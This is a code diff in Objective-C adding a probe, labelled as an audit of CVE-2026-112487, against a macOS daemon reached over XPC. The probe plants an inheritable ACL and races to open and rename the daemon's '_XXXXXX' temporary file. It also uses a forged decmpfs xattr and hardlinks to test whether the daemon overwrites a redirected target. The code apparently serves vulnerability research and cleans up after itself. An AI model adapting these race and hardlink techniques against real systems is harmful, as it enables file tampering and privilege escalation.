@@ -8,6 +8,10 @@
 #import <objc/message.h>
 #import <fcntl.h>
 #import <sys/stat.h>
+#import <sys/xattr.h>
+#if __has_include(<sys/acl.h>)
+#import <sys/acl.h>
+#endif
 #import <errno.h>
 #import <unistd.h>
 
@@ -1978,6 +1982,193 @@ static const KPXPCAPI *KPGetXPCAPI(void) {
                                         [[NSFileManager defaultManager] removeItemAtPath:realStgFile error:nil];
                                         [[NSFileManager defaultManager] removeItemAtPath:realStgTravFile error:nil];
                                         [[NSFileManager defaultManager] removeItemAtPath:realStgDir error:nil];
+
+                                        // CVE-2026-112487 staging ACL + _XXXXXX clone + decmpfs copyfile-hardlink audit (app-owned files only)
+                                        [KPLog.shared append:@"[xpc.daemons] GS stagingAclCopy start"];
+                                        int aclSetRc = -1, aclSetErr = 0, aclGotCnt = -1;
+                                        int stgRaceWon = 0, stgTmpUid = -1, stgOpenWrOk = 0, stgCopyMod = 0, stgCopyUid = -1;
+                                        NSString *stgCopyBody = @"";
+                                        {
+                                            typedef int (*KPMbrUidFn)(uid_t, uuid_t);
+                                            KPMbrUidFn mbrFn = (KPMbrUidFn)dlsym(RTLD_DEFAULT, "mbr_uid_to_uuid");
+#if __has_include(<sys/acl.h>)
+                                            typedef acl_t (*KPAclInitFn)(int);
+                                            typedef int (*KPAclCreateEntryFn)(acl_t *, acl_entry_t *);
+                                            typedef int (*KPAclSetTagFn)(acl_entry_t, acl_tag_t);
+                                            typedef int (*KPAclSetQualFn)(acl_entry_t, const void *);
+                                            typedef int (*KPAclGetPermsetFn)(acl_entry_t, acl_permset_t *);
+                                            typedef int (*KPAclAddPermFn)(acl_permset_t, acl_perm_t);
+                                            typedef int (*KPAclGetFlagsetFn)(acl_entry_t, acl_flagset_t *);
+                                            typedef int (*KPAclAddFlagFn)(acl_flagset_t, acl_flag_t);
+                                            typedef int (*KPAclSetFileFn)(const char *, acl_type_t, acl_t);
+                                            typedef acl_t (*KPAclGetFileFn)(const char *, acl_type_t);
+                                            typedef int (*KPAclGetEntryFn)(acl_t, int, acl_entry_t *);
+                                            typedef int (*KPAclFreeFn)(void *);
+                                            KPAclInitFn fnAclInit = (KPAclInitFn)dlsym(RTLD_DEFAULT, "acl_init");
+                                            KPAclCreateEntryFn fnAclCe = (KPAclCreateEntryFn)dlsym(RTLD_DEFAULT, "acl_create_entry");
+                                            KPAclSetTagFn fnAclTag = (KPAclSetTagFn)dlsym(RTLD_DEFAULT, "acl_set_tag_type");
+                                            KPAclSetQualFn fnAclQual = (KPAclSetQualFn)dlsym(RTLD_DEFAULT, "acl_set_qualifier");
+                                            KPAclGetPermsetFn fnAclGp = (KPAclGetPermsetFn)dlsym(RTLD_DEFAULT, "acl_get_permset");
+                                            KPAclAddPermFn fnAclAp = (KPAclAddPermFn)dlsym(RTLD_DEFAULT, "acl_add_perm");
+                                            KPAclGetFlagsetFn fnAclGf = (KPAclGetFlagsetFn)dlsym(RTLD_DEFAULT, "acl_get_flagset_np");
+                                            KPAclAddFlagFn fnAclAf = (KPAclAddFlagFn)dlsym(RTLD_DEFAULT, "acl_add_flag_np");
+                                            KPAclSetFileFn fnAclSf = (KPAclSetFileFn)dlsym(RTLD_DEFAULT, "acl_set_file");
+                                            KPAclGetFileFn fnAclGfFile = (KPAclGetFileFn)dlsym(RTLD_DEFAULT, "acl_get_file");
+                                            KPAclGetEntryFn fnAclGe = (KPAclGetEntryFn)dlsym(RTLD_DEFAULT, "acl_get_entry");
+                                            KPAclFreeFn fnAclFree = (KPAclFreeFn)dlsym(RTLD_DEFAULT, "acl_free");
+                                            if (mbrFn && fnAclInit && fnAclCe && fnAclTag && fnAclQual && fnAclGp && fnAclAp && fnAclGf && fnAclAf && fnAclSf && fnAclFree) {
+                                                uuid_t myUuid = {0};
+                                                if (mbrFn(getuid(), myUuid) == 0) {
+                                                    acl_t acl = fnAclInit(1);
+                                                    acl_entry_t ent = NULL;
+                                                    if (acl && fnAclCe(&acl, &ent) == 0) {
+                                                        fnAclTag(ent, ACL_EXTENDED_ALLOW);
+                                                        fnAclQual(ent, myUuid);
+                                                        acl_permset_t ps = NULL;
+                                                        if (fnAclGp(ent, &ps) == 0) {
+                                                            fnAclAp(ps, ACL_READ_DATA);
+                                                            fnAclAp(ps, ACL_WRITE_DATA);
+                                                            fnAclAp(ps, ACL_APPEND_DATA);
+                                                            fnAclAp(ps, ACL_READ_EXTATTRIBUTES);
+                                                            fnAclAp(ps, ACL_WRITE_EXTATTRIBUTES);
+                                                        }
+                                                        acl_flagset_t fs = NULL;
+                                                        if (fnAclGf(ent, &fs) == 0) {
+                                                            fnAclAf(fs, ACL_ENTRY_FILE_INHERIT);
+                                                            fnAclAf(fs, ACL_ENTRY_DIRECTORY_INHERIT);
+                                                        }
+                                                        errno = 0;
+                                                        aclSetRc = fnAclSf(liveStgPfx.fileSystemRepresentation, ACL_TYPE_EXTENDED, acl);
+                                                        aclSetErr = (aclSetRc == 0) ? 0 : errno;
+                                                    }
+                                                    if (acl) fnAclFree(acl);
+                                                }
+                                            }
+                                            if (fnAclGfFile && fnAclGe && fnAclFree) {
+                                                acl_t curAcl = fnAclGfFile(liveStgPfx.fileSystemRepresentation, ACL_TYPE_EXTENDED);
+                                                if (curAcl) {
+                                                    aclGotCnt = 0;
+                                                    acl_entry_t ge = NULL;
+                                                    for (int wh = ACL_FIRST_ENTRY; fnAclGe(curAcl, wh, &ge) == 0; wh = ACL_NEXT_ENTRY) {
+                                                        aclGotCnt++;
+                                                    }
+                                                    fnAclFree(curAcl);
+                                                }
+                                            }
+#endif
+                                            NSString *aclSrc = [liveStgPfx stringByAppendingPathComponent:@"kp5_acl_src.txt"];
+                                            NSString *aclStolen = [liveStgPfx stringByAppendingPathComponent:@"kp5_acl_stolen.txt"];
+                                            NSString *aclTmp = [aclSrc stringByAppendingString:@"_XXXXXX"];
+                                            [@"acl_probe_src" writeToFile:aclSrc atomically:YES encoding:NSUTF8StringEncoding error:nil];
+                                            int aFd = open(aclSrc.fileSystemRepresentation, O_RDONLY);
+                                            if (aFd >= 0) {
+                                                NSFileHandle *aFh = [[NSFileHandle alloc] initWithFileDescriptor:aFd closeOnDealloc:YES];
+                                                __block int pollDone = 0;
+                                                dispatch_semaphore_t rSem = dispatch_semaphore_create(0);
+                                                dispatch_queue_t rq = dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0);
+                                                dispatch_async(rq, ^{
+                                                    const char *tmpC = aclTmp.fileSystemRepresentation;
+                                                    const char *stlC = aclStolen.fileSystemRepresentation;
+                                                    for (int pi = 0; pi < 2500 && !pollDone; pi++) {
+                                                        struct stat tst = {0};
+                                                        if (lstat(tmpC, &tst) == 0) {
+                                                            stgTmpUid = (int)tst.st_uid;
+                                                            int wfd = open(tmpC, O_WRONLY);
+                                                            if (wfd >= 0) {
+                                                                stgOpenWrOk = 1;
+                                                                close(wfd);
+                                                            }
+                                                            if (rename(tmpC, stlC) == 0) {
+                                                                stgRaceWon = 1;
+                                                            }
+                                                            break;
+                                                        }
+                                                        usleep(20);
+                                                    }
+                                                    dispatch_semaphore_signal(rSem);
+                                                });
+                                                dispatch_semaphore_t aSem = dispatch_semaphore_create(0);
+                                                id pAcl = [nxOpen remoteObjectProxyWithErrorHandler:^(NSError *err) { (void)err; dispatch_semaphore_signal(aSem); }];
+                                                NSDictionary *aInfo = @{
+                                                    @"kGSAdditionName": [NSString stringWithFormat:@"kp5_acl_%d", getpid()],
+                                                    @"kGSAdditionNameSpace": @"com.apple.documentversions"
+                                                };
+                                                ((void (*)(id, SEL, int64_t, NSFileHandle *, NSDictionary *, void (^)(NSDictionary *, NSData *, NSData *, NSError *)))objc_msgSend)(
+                                                    pAcl, crAddSel, (int64_t)testRemoteId, aFh, aInfo, ^(NSDictionary *info, NSData *cd1, NSData *cd2, NSError *e) {
+                                                        (void)info; (void)cd1; (void)cd2; (void)e;
+                                                        dispatch_semaphore_signal(aSem);
+                                                    });
+                                                dispatch_semaphore_wait(aSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
+                                                pollDone = 1;
+                                                dispatch_semaphore_wait(rSem, dispatch_time(DISPATCH_TIME_NOW, 300 * NSEC_PER_MSEC));
+                                                [aFh closeFile];
+                                            }
+                                            // Test decmpfs fallback + hardlink destination in app-owned staging dir
+                                            NSString *copySrc = [liveStgPfx stringByAppendingPathComponent:@"kp5_cpy_src.txt"];
+                                            NSString *copySrcLnk = [liveStgPfx stringByAppendingPathComponent:@"kp5_cpy_src_lnk.txt"];
+                                            NSString *copyTarget = [liveStgPfx stringByAppendingPathComponent:@"kp5_cpy_target.txt"];
+                                            NSString *copyDst1 = [copySrc stringByAppendingString:@"_XXXXXX"];
+                                            NSString *copyDst2 = [copySrcLnk stringByAppendingString:@"_XXXXXX"];
+                                            [@"NEW_COPY_SRC" writeToFile:copySrc atomically:YES encoding:NSUTF8StringEncoding error:nil];
+                                            [@"ORIG_TARGET" writeToFile:copyTarget atomically:YES encoding:NSUTF8StringEncoding error:nil];
+                                            unlink(copySrcLnk.fileSystemRepresentation);
+                                            unlink(copyDst1.fileSystemRepresentation);
+                                            unlink(copyDst2.fileSystemRepresentation);
+                                            link(copySrc.fileSystemRepresentation, copySrcLnk.fileSystemRepresentation);
+                                            link(copyTarget.fileSystemRepresentation, copyDst1.fileSystemRepresentation);
+                                            link(copyTarget.fileSystemRepresentation, copyDst2.fileSystemRepresentation);
+                                            static const uint8_t decmpVal[11] = { 0x01, 0x00, 0x00, 0x00, 0x04, 0x00, 0x00, 0x00, 'r', 'a', 'w' };
+                                            setxattr(copySrc.fileSystemRepresentation, "com.apple.decmpfs", decmpVal, sizeof(decmpVal), 0, 0);
+                                            int cFd = open(copySrc.fileSystemRepresentation, O_RDONLY);
+                                            if (cFd >= 0) {
+                                                NSFileHandle *cFh = [[NSFileHandle alloc] initWithFileDescriptor:cFd closeOnDealloc:YES];
+                                                dispatch_semaphore_t cSem = dispatch_semaphore_create(0);
+                                                id pCpy = [nxOpen remoteObjectProxyWithErrorHandler:^(NSError *err) { (void)err; dispatch_semaphore_signal(cSem); }];
+                                                NSDictionary *cInfo = @{
+                                                    @"kGSAdditionName": [NSString stringWithFormat:@"kp5_cpy_%d", getpid()],
+                                                    @"kGSAdditionNameSpace": @"com.apple.documentversions"
+                                                };
+                                                ((void (*)(id, SEL, int64_t, NSFileHandle *, NSDictionary *, void (^)(NSDictionary *, NSData *, NSData *, NSError *)))objc_msgSend)(
+                                                    pCpy, crAddSel, (int64_t)testRemoteId, cFh, cInfo, ^(NSDictionary *info, NSData *cd1, NSData *cd2, NSError *e) {
+                                                        (void)info; (void)cd1; (void)cd2; (void)e;
+                                                        dispatch_semaphore_signal(cSem);
+                                                    });
+                                                dispatch_semaphore_wait(cSem, dispatch_time(DISPATCH_TIME_NOW, 800 * NSEC_PER_MSEC));
+                                                [cFh closeFile];
+                                            }
+                                            struct stat ctSt = {0};
+                                            if (stat(copyTarget.fileSystemRepresentation, &ctSt) == 0) stgCopyUid = (int)ctSt.st_uid;
+                                            NSString *readBack = [NSString stringWithContentsOfFile:copyTarget encoding:NSUTF8StringEncoding error:nil];
+                                            if (readBack) {
+                                                stgCopyBody = readBack;
+                                                stgCopyMod = ![readBack isEqualToString:@"ORIG_TARGET"];
+                                            }
+                                            unlink(aclSrc.fileSystemRepresentation);
+                                            unlink(aclStolen.fileSystemRepresentation);
+                                            unlink(aclTmp.fileSystemRepresentation);
+                                            unlink(copySrc.fileSystemRepresentation);
+                                            unlink(copySrcLnk.fileSystemRepresentation);
+                                            unlink(copyDst1.fileSystemRepresentation);
+                                            unlink(copyDst2.fileSystemRepresentation);
+                                            unlink(copyTarget.fileSystemRepresentation);
+#if __has_include(<sys/acl.h>)
+                                            if (aclSetRc == 0) {
+                                                acl_t (*fnAclInitClr)(int) = (acl_t (*)(int))dlsym(RTLD_DEFAULT, "acl_init");
+                                                int (*fnAclSfClr)(const char *, acl_type_t, acl_t) = (int (*)(const char *, acl_type_t, acl_t))dlsym(RTLD_DEFAULT, "acl_set_file");
+                                                int (*fnAclFreeClr)(void *) = (int (*)(void *))dlsym(RTLD_DEFAULT, "acl_free");
+                                                if (fnAclInitClr && fnAclSfClr && fnAclFreeClr) {
+                                                    acl_t emptyAcl = fnAclInitClr(0);
+                                                    if (emptyAcl) {
+                                                        fnAclSfClr(liveStgPfx.fileSystemRepresentation, ACL_TYPE_EXTENDED, emptyAcl);
+                                                        fnAclFreeClr(emptyAcl);
+                                                    }
+                                                }
+                                            }
+#endif
+                                        }
+                                        [report appendFormat:@"  GS stagingAclCopy(112487): aclSet=%d(%d) aclCnt=%d tmpUid=%d wr=%d race=%d cpyMod=%d cpyUid=%d body=%@\n",
+                                         aclSetRc, aclSetErr, aclGotCnt, stgTmpUid, stgOpenWrOk, stgRaceWon, stgCopyMod, stgCopyUid,
+                                         stgCopyBody.length ? stgCopyBody : @"nil"];
                                     }
                                 }
 
